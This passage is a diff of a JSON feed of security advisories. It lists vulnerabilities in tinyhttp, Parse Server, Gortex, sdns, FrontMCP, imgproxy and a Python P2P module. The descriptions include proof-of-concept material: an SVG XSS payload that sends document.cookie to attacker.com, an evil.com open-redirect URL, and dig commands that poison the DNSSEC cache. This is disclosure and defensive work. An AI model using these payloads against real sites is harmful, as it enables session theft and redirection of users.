       "epss": 0.0057
     },
     {
-      "id": "CVE-2026-85989",
-      "ghsaId": "GHSA-8q4p-mhxr-fq83",
-      "cve": "CVE-2026-85989",
-      "cwe": "CWE-20",
-      "sev": "medium",
-      "summary": "tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res",
-      "description": "### Summary\n_A vulnerability exists in the `@tinyhttp/res` package where the `setLocationHeader` function fails to properly encode or reject backslash (`\\`) characters in the authority portion of a URL. This can lead to an Open Redirect when user-controlled input is passed to `res.redirect()` or `res.location()`._\n\nThis behavior is a discrepancy from Express.js v5, which mitigates this by using the `encodeurl` library to properly encode dangerous characters in the entire URL. Tinyhttp's custom implementation in `packages/res/src/headers.ts` explicitly allows backslashes in the regex match and only encodes the path portion, leaving the authority vulnerable.\n\n### Details\nAffected file(s): `packages/res/src/header.ts`\nFunction: `setLocationHeader`\nLine: 36 - 51\nRegex: schemeAndHostRegExp\n\nSnippet:\n```\nconst charsetRegExp = /;\\s*charset\\s*=/\nconst schemeAndHostRegExp = /^(?:[a-zA-Z][a-zA-Z0-9+.-]*:)?\\/\\/[^\\\\/?#]+/\n```\n\nAnalysis:\n`setLocationHeader` uses regex to match the scheme + host portion of the URL and only decodes the portion _**after**_ the match\n\nThe regex used in `schemeAndHostRegExp` is defined as:\n`/^(?:[a-zA-Z][a-zA-Z0-9+.-]*:)?\\/\\/[^\\\\/?#]+/`\n\nwhere the part `[^\\\\/?#]` _**explicitly allow backslashes**_ in the authority.\n\nwhen an URL like `http://evil.com\\@trusted.com` is processed the backslash is preserved in raw form in the HTTP `Location` header.\n\nwhile most modern browsers seems to handle this differently, there exists some unpredictable outcome especially from the legacy or older browser or parsing implementation that a backslash (`\\`) in the authority portion of an URL is treated the similarly to a forward slash (`/').\n\nas for the example `http://evil.com\\@trusted.com` some older browser or certain parsing implementation may interpret the authority as just `evil.com`, ignoring everything after the backslash,  or treating the entire segment `evil.com\\@trusted.com` as an userinfo. Either case, the redirect may land on `evil.com`.\n\n### PoC\n#### Prequisite (used during testing):\n- Node.js >= 16.10.0\n- `tsx` or `ts-node`\n\n#### PoC Server (server.ts)\n```\nimport { App } from '@tinyhttp/app'                                                                               \n                                                                                                                      \n    const app = new App()                                                                                             \n                                             ",
-      "publishedAt": "2026-12-11T00:38:47Z",
-      "updatedAt": "2026-12-11T00:38:52Z",
-      "url": "https://github.com/advisories/GHSA-8q4p-mhxr-fq83",
-      "references": [
-        "https://github.com/tinyhttp/tinyhttp/security/advisories/GHSA-8q4p-mhxr-fq83",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-85989",
-        "https://github.com/tinyhttp/tinyhttp/pull/514",
-        "https://github.com/tinyhttp/tinyhttp/commit/4869a413e4c0b3adb9ff5cb68dedeb45f282cd1a",
-        "https://github.com/tinyhttp/tinyhttp/releases/tag/@tinyhttp/res@2.2.13",
-        "https://github.com/advisories/GHSA-8q4p-mhxr-fq83"
-      ],
-      "patchUrls": [
-        "https://github.com/tinyhttp/tinyhttp/pull/514",
-        "https://github.com/tinyhttp/tinyhttp/commit/4869a413e4c0b3adb9ff5cb68dedeb45f282cd1a"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@tinyhttp/res",
-          "ge": "2.2.11",
-          "lt": "2.2.13",
-          "id": "CVE-2026-85989",
-          "ghsaId": "GHSA-8q4p-mhxr-fq83",
-          "cve": "CVE-2026-85989",
-          "cwe": "CWE-20",
-          "sev": "medium",
-          "note": "tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0057
-    },
-    {
       "id": "CVE-2026-129294",
       "ghsaId": "GHSA-65mr-5frw-93xf",
       "cve": "CVE-2026-129294",
@@ -27069,56 +27205,6 @@
       "epss": 0.0054
     },
     {
-      "id": "CVE-2026-32944",
-      "ghsaId": "GHSA-9xp9-j92r-p88v",
-      "cve": "CVE-2026-32944",
-      "cwe": "CWE-674",
-      "sev": "high",
-      "summary": "Parse Server crash via deeply nested query condition operators",
-      "description": "### Impact\n\nAn unauthenticated attacker can crash the Parse Server process by sending a single request with deeply nested query condition operators. This terminates the server and denies service to all connected clients.\n\n### Patches\n\nA depth limit for query condition operator nesting has been added via the `requestComplexity.queryDepth` server option. The option is disabled by default to avoid a breaking change. To mitigate, upgrade and set the option to a value appropriate for your app.\n\n### Workarounds\n\nNone.",
-      "publishedAt": "2026-03-17T17:35:52Z",
-      "updatedAt": "2026-11-09T01:43:35Z",
-      "url": "https://github.com/advisories/GHSA-9xp9-j92r-p88v",
-      "references": [
-        "https://github.com/parse-community/parse-server/security/advisories/GHSA-9xp9-j92r-p88v",
-        "https://github.com/parse-community/parse-server/pull/10202",
-        "https://github.com/parse-community/parse-server/pull/10203",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-32944",
-        "https://github.com/advisories/GHSA-9xp9-j92r-p88v"
-      ],
-      "patchUrls": [
-        "https://github.com/parse-community/parse-server/pull/10202",
-        "https://github.com/parse-community/parse-server/pull/10203"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "parse-server",
-          "ge": "9.0.0",
-          "lt": "9.6.0-alpha.21",
-          "id": "CVE-2026-32944",
-          "ghsaId": "GHSA-9xp9-j92r-p88v",
-          "cve": "CVE-2026-32944",
-          "cwe": "CWE-674",
-          "sev": "high",
-          "note": "Parse Server crash via deeply nested query condition operators"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "parse-server",
-          "lt": "8.6.45",
-          "id": "CVE-2026-32944",
-          "ghsaId": "GHSA-9xp9-j92r-p88v",
-          "cve": "CVE-2026-32944",
-          "cwe": "CWE-674",
-          "sev": "high",
-          "note": "Parse Server crash via deeply nested query condition operators"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0054
-    },
-    {
       "id": "CVE-2026-77515",
       "ghsaId": "GHSA-xwh8-95w6-jjqc",
       "cve": "CVE-2026-77515",
@@ -27903,6 +27989,56 @@
           "cwe": "CWE-285",
           "sev": "critical",
           "note": "node-opcua: Namespace-Level RBAC Fail-Open - Anonymous Write/Call Bypass via Unbound `DefaultRolePermissions"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0053
+    },
+    {
+      "id": "CVE-2026-32944",
+      "ghsaId": "GHSA-9xp9-j92r-p88v",
+      "cve": "CVE-2026-32944",
+      "cwe": "CWE-674",
+      "sev": "high",
+      "summary": "Parse Server crash via deeply nested query condition operators",
+      "description": "### Impact\n\nAn unauthenticated attacker can crash the Parse Server process by sending a single request with deeply nested query condition operators. This terminates the server and denies service to all connected clients.\n\n### Patches\n\nA depth limit for query condition operator nesting has been added via the `requestComplexity.queryDepth` server option. The option is disabled by default to avoid a breaking change. To mitigate, upgrade and set the option to a value appropriate for your app.\n\n### Workarounds\n\nNone.",
+      "publishedAt": "2026-03-17T17:35:52Z",
+      "updatedAt": "2026-11-09T01:43:35Z",
+      "url": "https://github.com/advisories/GHSA-9xp9-j92r-p88v",
+      "references": [
+        "https://github.com/parse-community/parse-server/security/advisories/GHSA-9xp9-j92r-p88v",
+        "https://github.com/parse-community/parse-server/pull/10202",
+        "https://github.com/parse-community/parse-server/pull/10203",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-32944",
+        "https://github.com/advisories/GHSA-9xp9-j92r-p88v"
+      ],
+      "patchUrls": [
+        "https://github.com/parse-community/parse-server/pull/10202",
+        "https://github.com/parse-community/parse-server/pull/10203"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "parse-server",
+          "ge": "9.0.0",
+          "lt": "9.6.0-alpha.21",
+          "id": "CVE-2026-32944",
+          "ghsaId": "GHSA-9xp9-j92r-p88v",
+          "cve": "CVE-2026-32944",
+          "cwe": "CWE-674",
+          "sev": "high",
+          "note": "Parse Server crash via deeply nested query condition operators"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "parse-server",
+          "lt": "8.6.45",
+          "id": "CVE-2026-32944",
+          "ghsaId": "GHSA-9xp9-j92r-p88v",
+          "cve": "CVE-2026-32944",
+          "cwe": "CWE-674",
+          "sev": "high",
+          "note": "Parse Server crash via deeply nested query condition operators"
         }
       ],
       "kev": false,
@@ -31390,6 +31526,43 @@
       "epss": 0.0047
     },
     {
+      "id": "CVE-2026-87003",
+      "ghsaId": "GHSA-6vhf-4wcm-2r83",
+      "cve": "CVE-2026-87003",
+      "cwe": "CWE-59",
+      "sev": "medium",
+      "summary": "Gortex: Symlink Following in Indexer File-Walk Allows Out-of-Repo Content Disclosure via search_text",
+      "description": "## Summary\nAn improper link resolution flaw in gortex's repository indexer allows a symlinked *file* entry pointing outside the indexed repository root to be silently walked, content-indexed, and later served verbatim — including to a fully out-of-root target — by the `search_text` MCP tool's live re-read sink, which never applies the project's own `guardSymlinkWithinRepo` confinement check.\n\n## Product\n`zzet/gortex` — https://github.com/zzet/gortex\n\n## Tested Version\nCommit `b5a63e25c0719c8ce935e59abf85618e2b4b1e64` (`git describe`: `v0.62.0-35-gb5a63e25`), the repository HEAD at audit time. Confirmed still present at the latest tagged release `v0.62.0`, i.e. after the fix for the unrelated `GHSA-w42c-h7hr-f67p` (`v0.55.0`) landed.\n\n## Reporter Estimated CVSS v3.1\n**`CVSS:3.1/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N` — 5.5 (Medium)**\n\n- `AV:L` — matches this project's own scoring precedent for its MCP surface (`GHSA-w42c-h7hr-f67p` also used `AV:L`): the default deployment is a local MCP daemon reached over stdio by the agent process on the same host; `AV:N` would only apply to the opt-in `--http-addr` mode.\n- `UI:R` — requires the MCP client (an LLM agent, or a human via `gortex call`) to issue a `search_text` / `search_text regexp:true` call. A broad literal (e.g. a single common character) or a matching regex (`.`) against an indexed repo containing the planted symlink is sufficient to dump the target file — no secret knowledge of its contents needed — so this is a low bar, but it is a distinct action from mere indexing.\n- `C:H` — arbitrary-file-content disclosure, unbounded by repo boundaries, of anything the daemon's OS user can read (SSH keys, cloud credential files, sibling tenants' repos in a multi-repo daemon, etc.), returned verbatim in the tool response.\n- `I:N` / `A:N` — this is a pure read-path bug; nothing is written or made unavailable.\n\n## Details\n\n### Root cause 1 — the indexer walk never checks for symlinked file entries\n`internal/indexer/indexer.go:2549-2604`, the primary corpus-admission walk:\n\n```go\nerr = filepath.WalkDir(absRoot, func(path string, d os.DirEntry, err error) error {\n    if err != nil { return nil }\n    if d.IsDir() {\n        if idx.shouldPruneDir(path, absRoot) { return filepath.SkipDir }\n        return nil\n    }\n    lang, ok := idx.effectiveLanguage(path, nil)   // detects by extension; symlink name is enough\n    if !ok { return nil }\n    if idx.shouldExclude(path, absRoot, false) { return nil }\n    info, statErr := d.Info",
+      "publishedAt": "2026-12-11T22:22:43Z",
+      "updatedAt": "2026-12-11T22:22:46Z",
+      "url": "https://github.com/advisories/GHSA-6vhf-4wcm-2r83",
+      "references": [
+        "https://github.com/zzet/gortex/security/advisories/GHSA-6vhf-4wcm-2r83",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-87003",
+        "https://github.com/zzet/gortex/commit/d79d6af909476b639f60fc9450c7713e818e2f76",
+        "https://github.com/zzet/gortex/releases/tag/v0.63.0",
+        "https://github.com/advisories/GHSA-6vhf-4wcm-2r83"
+      ],
+      "patchUrls": [
+        "https://github.com/zzet/gortex/commit/d79d6af909476b639f60fc9450c7713e818e2f76"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/zzet/gortex",
+          "lt": "0.63.0",
+          "id": "CVE-2026-87003",
+          "ghsaId": "GHSA-6vhf-4wcm-2r83",
+          "cve": "CVE-2026-87003",
+          "cwe": "CWE-59",
+          "sev": "medium",
+          "note": "Gortex: Symlink Following in Indexer File-Walk Allows Out-of-Repo Content Disclosure via search_text"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0046
+    },
+    {
       "id": "CVE-2026-77419",
       "ghsaId": "GHSA-6w35-hmhh-pv63",
       "cve": "CVE-2026-77419",
@@ -34657,50 +34830,39 @@
       "epss": 0.0043
     },
     {
-      "id": "CVE-2026-67532",
-      "ghsaId": "GHSA-hvvp-67p3-j379",
-      "cve": "CVE-2026-67532",
-      "cwe": "CWE-287",
+      "id": "CVE-2026-85998",
+      "ghsaId": "GHSA-g5mh-6738-qgh9",
+      "cve": "CVE-2026-85998",
+      "cwe": "CWE-345",
       "sev": "high",
-      "summary": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`",
-      "description": "### Summary\n\n`verifyTransparentToken()` in `@frontmcp/auth` v1.4.0 extracts the `iss` claim from the unverified JWT payload and appends it to the issuer allowlist passed to `jose`'s `jwtVerify`. This makes the issuer check a tautology — a token's own claimed issuer is always accepted — allowing any token signed by a configured JWKS key to authenticate regardless of its actual issuer. Additionally, the `session:verify` flow in `@frontmcp/sdk` performs no `aud` claim validation after a successful transparent-mode verification, enabling cross-service token reuse. Both flaws are remotely exploitable by a low-privileged attacker and together allow complete authentication bypass on any MCP/HTTP route protected by transparent auth mode.\n\n### Details\n\n**Flaw 1 — Issuer validation bypass (`libs/auth/src/jwks/jwks.service.ts:112–118`)**\n\n`verifyTransparentToken()` decodes the JWT payload *before* any cryptographic verification and adds the decoded `iss` claim to the `issuer` array supplied to `jwtVerify`:\n\n```ts\n// libs/auth/src/jwks/jwks.service.ts:112-118\nconst draftPayload = decodeJwtPayloadSafe(token);\nconst JWKS = createLocalJWKSet(jwks);\nconst { payload, protectedHeader } = await jwtVerify(token, JWKS, {\n  issuer: [normalizeIssuer(p.issuerUrl)].concat(\n    (draftPayload?.['iss'] ? [draftPayload['iss']] : []) as string[],\n  ),\n});\n```\n\nBecause `token.iss` is always in the set `{configuredIssuer, token.iss}`, the issuer constraint is trivially satisfied for any token that passes signature verification. An attacker who holds a JWT signed by the JWKS key (e.g. a legitimate token issued to them by the same IdP for a different service) can set an arbitrary `iss` value and have it accepted by the victim service.\n\n**Flaw 2 — Missing audience validation (`libs/sdk/src/auth/flows/session.verify.flow.ts:414–443`)**\n\nAfter `verifyTransparentToken()` returns `ok: true`, the `session:verify` flow only checks the `scope` claim; the `aud` claim is never validated:\n\n```ts\n// libs/sdk/src/auth/flows/session.verify.flow.ts:414-443\nif (result.ok) {\n  this.state.set({ jwtPayload: result.payload });\n  // Check required scopes (RFC 6750 §3.1) ...\n  ...\n  return;\n}\n```\n\nThis means a legitimate token issued for service A (audience `https://service-a.example`) is accepted unchanged by service B.\n\n**Taint data-flow path:**\n\n1. `libs/sdk/src/scope/flows/http.request.flow.ts:209` — HTTP request enters auth gate via `scope.runFlow('session:verify', { request })`.\n2. `libs/sdk/src/auth/flow",
-      "publishedAt": "2026-12-11T17:53:21Z",
-      "updatedAt": "2026-12-11T17:53:24Z",
-      "url": "https://github.com/advisories/GHSA-hvvp-67p3-j379",
+      "summary": "sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients",
+      "description": "### Summary\n\nA validating sdns instance (dnssec = \"on\") does not isolate the DNSSEC validation state of cached data across the CD (Checking Disabled) bit. A single query with CD=1 for a Bogus (validation-failing) name causes sdns to cache the unvalidated answer and then serve it as NOERROR to subsequent CD=0 queries — which, per DNSSEC, must receive SERVFAIL.\n\nThe effect is a DNSSEC downgrade / cache-poisoning primitive: on any resolver shared by more than one client, a client that sends CD=1 (or an attacker able to send queries to the resolver) can suppress DNSSEC validation for other clients who did not ask for it.\n\n### Affected version\n\n- Confirmed on sdns 1.7.2 (tested via the c1982/sdns:1.7.2 image).\n\n### PoC\n\nMinimal validating config sdns.conf:\n\n```\nbind = \":53\"\ndnssec = \"on\"\n# root trust anchors auto-bootstrap on first start\n```\n\nStart a fresh instance (cold cache):\n```\ndocker run --rm -d --name sdns \\\n-p 127.0.0.1:1053:53/udp -p 127.0.0.1:1053:53/tcp \\\n-v \"$PWD/sdns.conf:/sdns.conf:ro\" c1982/sdns:1.7.2\nsleep 6   # let trust anchors bootstrap\n```\n\nTest domain: dnssec-failed.org (Verisign's deliberately-Bogus DNSSEC test zone; brokendnssec.net reproduces identically).\n\nBaseline — cold cache, CD=0 (proves sdns validates):\n```\ndig @127.0.0.1 -p 1053 dnssec-failed.org A +noall +comment\n# → status: SERVFAIL      ✅ correctly rejects Bogus\n```\n\nPoisoning — fresh cold cache, CD=1 first, then CD=0:\n```\n# recreate the container to guarantee a cold cache, then:\ndig @127.0.0.1 -p 1053 dnssec-failed.org A +cd  +noall +comment   # attacker/opt-out query\n# → status: NOERROR       (expected: CD=1 suppresses SERVFAIL for THIS client)\n\ndig @127.0.0.1 -p 1053 dnssec-failed.org A       +noall +comment   # victim, validating\n# → status: NOERROR       ❌ BUG: must be SERVFAIL\n```\n\n## Expected vs actual\n\n| Query (same cold cache) | Expected | sdns 1.7.2 actual |\n|---|---|---|\n| CD=0, Bogus name | SERVFAIL | SERVFAIL ✅ |\n| CD=1, Bogus name (poison) | NOERROR (answer returned to this client) | NOERROR ✅ |\n| CD=0, Bogus name (victim, after CD=1) | **SERVFAIL** | **NOERROR** ❌ |\n\nThe victim's answer is served from cache (countdown TTL, no re-validation).\n\n## Comparison — Knot Resolver 6.4.0 (correct behavior)\n\nIdentical procedure, same test domains:\n\n| Query | Knot 6.4.0 |\n|---|---|\n| CD=1 (poison) | NOERROR (answer to the CD client) |\n| CD=0 (victim) | **SERVFAIL** ✅ |\n\n\nKnot validates regardless of CD, stores the Bogus verdict with the cache entry, returns the data only to ",
+      "publishedAt": "2026-12-11T17:58:38Z",
+      "updatedAt": "2026-12-11T17:58:40Z",
+      "url": "https://github.com/advisories/GHSA-g5mh-6738-qgh9",
       "references": [
-        "https://github.com/agentfront/frontmcp/security/advisories/GHSA-hvvp-67p3-j379",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-67532",
-        "https://github.com/agentfront/frontmcp/pull/502",
-        "https://github.com/agentfront/frontmcp/commit/f741765e56000214772fe7a657332b8ee6f8a7b6",
-        "https://github.com/agentfront/frontmcp/releases/tag/v1.5.4",
-        "https://github.com/advisories/GHSA-hvvp-67p3-j379"
+        "https://github.com/semihalev/sdns/security/advisories/GHSA-g5mh-6738-qgh9",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85998",
+        "https://github.com/semihalev/sdns/pull/505",
+        "https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d",
+        "https://github.com/semihalev/sdns/releases/tag/v1.7.3",
+        "https://github.com/advisories/GHSA-g5mh-6738-qgh9"
       ],
       "patchUrls": [
-        "https://github.com/agentfront/frontmcp/pull/502",
-        "https://github.com/agentfront/frontmcp/commit/f741765e56000214772fe7a657332b8ee6f8a7b6"
+        "https://github.com/semihalev/sdns/pull/505",
+        "https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d"
       ],
       "packages": [
         {
-          "ecosystem": "npm",
-          "name": "@frontmcp/auth",
-          "lt": "1.5.4",
-          "id": "CVE-2026-67532",
-          "ghsaId": "GHSA-hvvp-67p3-j379",
-          "cve": "CVE-2026-67532",
-          "cwe": "CWE-287",
+          "ecosystem": "go",
+          "name": "github.com/semihalev/sdns",
+          "lt": "1.7.3",
+          "id": "CVE-2026-85998",
+          "ghsaId": "GHSA-g5mh-6738-qgh9",
+          "cve": "CVE-2026-85998",
+          "cwe": "CWE-345",
           "sev": "high",
-          "note": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@frontmcp/sdk",
-          "lt": "1.5.4",
-          "id": "CVE-2026-67532",
-          "ghsaId": "GHSA-hvvp-67p3-j379",
-          "cve": "CVE-2026-67532",
-          "cwe": "CWE-287",
-          "sev": "high",
-          "note": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`"
+          "note": "sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients"
         }
       ],
       "kev": false,
@@ -39201,6 +39363,43 @@
       "epss": 0.0036
     },
     {
+      "id": "CVE-2026-97383",
+      "ghsaId": "GHSA-fph3-ppxq-vg3g",
+      "cve": "CVE-2026-97383",
+      "cwe": "CWE-532",
+      "sev": "medium",
+      "summary": "AbstractIntegratedModule: Exposed authentication Security Vulnerability in the P2P Layer",
+      "description": "### Vulnerabilities and Impacts\n- AbstractIntegratedModule has a Vulnerability in its P2P Layer using Socket based comms, The Vulnerability includes:\n\n- Vulnerability — auth token logged in plaintext in specific edge Cases during production (line 5929)\nCONFIRMED:\nprint(f'|| Authenticating agent: {agent_id} with token: {token}')\nlogger.info(f\"[==] Authenticating agent: {agent_id} with token: {token}\")\nBoth stdout AND log file contain the auth token in plaintext when the conditions matched during production, possible leftover of debugging process that only triggers in specific Scenarios, still worth noticing,\nAnyone with log access can extract valid tokens.\n\n- Patches\nThe Problem Has been Patched along with other related Vulnerabilities, the underlying patches are:\nFixed in 0.8.2:\n→ Empty allowed_ips in PRODUCTION/HARDENED mode now DENIES\nexternal IPs instead of allowing all\n→ Startup validation warns about dangerous config combinations\n→ Loopback (127.0.0.1) always permitted for local agent comms\n→ DEVELOPMENT/STAGING retains allow-all behavior with explicit warning\nsince local P2P testing requires it\n-> used json.loads encoded with utf-8 for better security.\nAll users who must use P2P For Deployment must use version 0.8.2+ To avoid the Stated vulnerabilities.\n\n- Workarounds\nAbstractIntegratedModule Already Has Robust SSL Based Authentication and Rate Limiting security to prevent this Vulnerabilities in older version, these Security features are already hardened.\n\n- Credits:\nDU Hongfei\nInstitute of Software, Chinese Academy of Sciences",
+      "publishedAt": "2026-12-11T22:19:03Z",
+      "updatedAt": "2026-12-11T22:19:06Z",
+      "url": "https://github.com/advisories/GHSA-fph3-ppxq-vg3g",
+      "references": [
+        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/security/advisories/GHSA-fph3-ppxq-vg3g",
+        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/commit/21501da815a782d18383b2746fffc1115a367e50",
+        "https://github.com/Micro-Novelty/abstract-modules/releases/tag/v0.8.2",
+        "https://github.com/advisories/GHSA-fph3-ppxq-vg3g"
+      ],
+      "patchUrls": [
+        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/commit/21501da815a782d18383b2746fffc1115a367e50"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "AbstractIntegratedModule",
+          "ge": "0.1.0",
+          "lt": "0.8.2",
+          "id": "CVE-2026-97383",
+          "ghsaId": "GHSA-fph3-ppxq-vg3g",
+          "cve": "CVE-2026-97383",
+          "cwe": "CWE-532",
+          "sev": "medium",
+          "note": "AbstractIntegratedModule: Exposed authentication Security Vulnerability in the P2P Layer"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0035
+    },
+    {
       "id": "CVE-2026-85991",
       "ghsaId": "GHSA-x885-hr98-9crg",
       "cve": "CVE-2026-85991",
@@ -40511,6 +40710,45 @@
       "epss": 0.0033
     },
     {
+      "id": "CVE-2026-115583",
+      "ghsaId": "GHSA-96f3-j94p-x9jv",
+      "cve": "CVE-2026-115583",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization",
+      "description": "### Summary\nThere is a cross-site scripting (XSS) vulnerability in imgproxy's SVG sanitization logic. When `IMGPROXY_SANITIZE_SVG` is enabled, the sanitizer correctly strips dangerous tags and event handler attributes, but it fails to filter `javascript:` scheme URIs in `href` attributes on `<a>` elements. This means a malicious SVG containing a clickable link with a `javascript:` payload will pass through sanitization completely intact, and any downstream application that treats the output as safe HTML could expose its users to XSS.\n\n### Details\nThe problem is that the href-stripping logic in `svg.go` (lines 113–122) was written specifically to handle `<use>` elements — a known SVG attack vector — but the same dangerous pattern is possible on `<a>` elements too. When the server receives an SVG containing `<a href=\"javascript:...\">`, the sanitizer walks the element tree, checks whether the tag is a blocked element like `script` or `iframe`, strips any `on*` event handler attributes listed in `unsafe_attrs.go`, and then only removes the `href` if the current tag happens to be `use`. Because the code checks the tag name before deciding whether to strip `href`, an `<a>` element with a `javascript:` URI simply isn't covered. The malicious href survives sanitization unchanged and appears in the output as if it were legitimate. A direct imgproxy response does include a CSP sandbox header that provides some protection, but any downstream consumer that embeds or re-serves the sanitized SVG content without that header is fully exposed.\n\n### PoC\nThe following SVG demonstrates the issue — after passing through imgproxy with sanitization enabled, the `javascript:` href will be present and unmodified in the output, ready to execute when a user clicks the rendered element.\n\n```\n# Malicious SVG:\n# <svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"javascript:fetch('https://attacker.com/?c='+document.cookie)\"><rect width=\"200\" height=\"100\" fill=\"blue\"/><text y=\"50\">Click me</text></a></svg>\n# After imgproxy sanitization, the javascript: href is preserved in output\n```\n\n### Impact\nAny application that embeds imgproxy-sanitized SVGs and treats them as safe content could expose its users to XSS attacks. A user who clicks a visible element inside such an SVG (like a button or labeled shape) would trigger the attacker's JavaScript, potentially leaking session cookies or other sensitive data.\n\n### Fix\nExtend the href-filtering logic in `sanitizeElement` to apply to all elements, ",
+      "publishedAt": "2026-12-09T22:08:01Z",
+      "updatedAt": "2026-12-09T22:08:04Z",
+      "url": "https://github.com/advisories/GHSA-96f3-j94p-x9jv",
+      "references": [
+        "https://github.com/imgproxy/imgproxy/security/advisories/GHSA-96f3-j94p-x9jv",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-115583",
+        "https://github.com/imgproxy/imgproxy/pull/1702",
+        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1",
+        "https://github.com/imgproxy/imgproxy/releases/tag/v4.0.12",
+        "https://github.com/advisories/GHSA-96f3-j94p-x9jv"
+      ],
+      "patchUrls": [
+        "https://github.com/imgproxy/imgproxy/pull/1702",
+        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/imgproxy/imgproxy/v4",
+          "lt": "4.0.12",
+          "id": "CVE-2026-115583",
+          "ghsaId": "GHSA-96f3-j94p-x9jv",
+          "cve": "CVE-2026-115583",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0033
+    },
+    {
       "id": "CVE-2026-142637",
       "ghsaId": "GHSA-ch34-gjmh-c4hp",
       "cve": "CVE-2026-142637",
@@ -40901,82 +41139,6 @@
       ],
       "kev": false,
       "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-87003",
-      "ghsaId": "GHSA-6vhf-4wcm-2r83",
-      "cve": "CVE-2026-87003",
-      "cwe": "CWE-59",
-      "sev": "medium",
-      "summary": "Gortex: Symlink Following in Indexer File-Walk Allows Out-of-Repo Content Disclosure via search_text",
-      "description": "## Summary\nAn improper link resolution flaw in gortex's repository indexer allows a symlinked *file* entry pointing outside the indexed repository root to be silently walked, content-indexed, and later served verbatim — including to a fully out-of-root target — by the `search_text` MCP tool's live re-read sink, which never applies the project's own `guardSymlinkWithinRepo` confinement check.\n\n## Product\n`zzet/gortex` — https://github.com/zzet/gortex\n\n## Tested Version\nCommit `b5a63e25c0719c8ce935e59abf85618e2b4b1e64` (`git describe`: `v0.62.0-35-gb5a63e25`), the repository HEAD at audit time. Confirmed still present at the latest tagged release `v0.62.0`, i.e. after the fix for the unrelated `GHSA-w42c-h7hr-f67p` (`v0.55.0`) landed.\n\n## Reporter Estimated CVSS v3.1\n**`CVSS:3.1/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N` — 5.5 (Medium)**\n\n- `AV:L` — matches this project's own scoring precedent for its MCP surface (`GHSA-w42c-h7hr-f67p` also used `AV:L`): the default deployment is a local MCP daemon reached over stdio by the agent process on the same host; `AV:N` would only apply to the opt-in `--http-addr` mode.\n- `UI:R` — requires the MCP client (an LLM agent, or a human via `gortex call`) to issue a `search_text` / `search_text regexp:true` call. A broad literal (e.g. a single common character) or a matching regex (`.`) against an indexed repo containing the planted symlink is sufficient to dump the target file — no secret knowledge of its contents needed — so this is a low bar, but it is a distinct action from mere indexing.\n- `C:H` — arbitrary-file-content disclosure, unbounded by repo boundaries, of anything the daemon's OS user can read (SSH keys, cloud credential files, sibling tenants' repos in a multi-repo daemon, etc.), returned verbatim in the tool response.\n- `I:N` / `A:N` — this is a pure read-path bug; nothing is written or made unavailable.\n\n## Details\n\n### Root cause 1 — the indexer walk never checks for symlinked file entries\n`internal/indexer/indexer.go:2549-2604`, the primary corpus-admission walk:\n\n```go\nerr = filepath.WalkDir(absRoot, func(path string, d os.DirEntry, err error) error {\n    if err != nil { return nil }\n    if d.IsDir() {\n        if idx.shouldPruneDir(path, absRoot) { return filepath.SkipDir }\n        return nil\n    }\n    lang, ok := idx.effectiveLanguage(path, nil)   // detects by extension; symlink name is enough\n    if !ok { return nil }\n    if idx.shouldExclude(path, absRoot, false) { return nil }\n    info, statErr := d.Info",
-      "publishedAt": "2026-12-11T22:22:43Z",
-      "updatedAt": "2026-12-11T22:22:46Z",
-      "url": "https://github.com/advisories/GHSA-6vhf-4wcm-2r83",
-      "references": [
-        "https://github.com/zzet/gortex/security/advisories/GHSA-6vhf-4wcm-2r83",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-87003",
-        "https://github.com/zzet/gortex/commit/d79d6af909476b639f60fc9450c7713e818e2f76",
-        "https://github.com/zzet/gortex/releases/tag/v0.63.0",
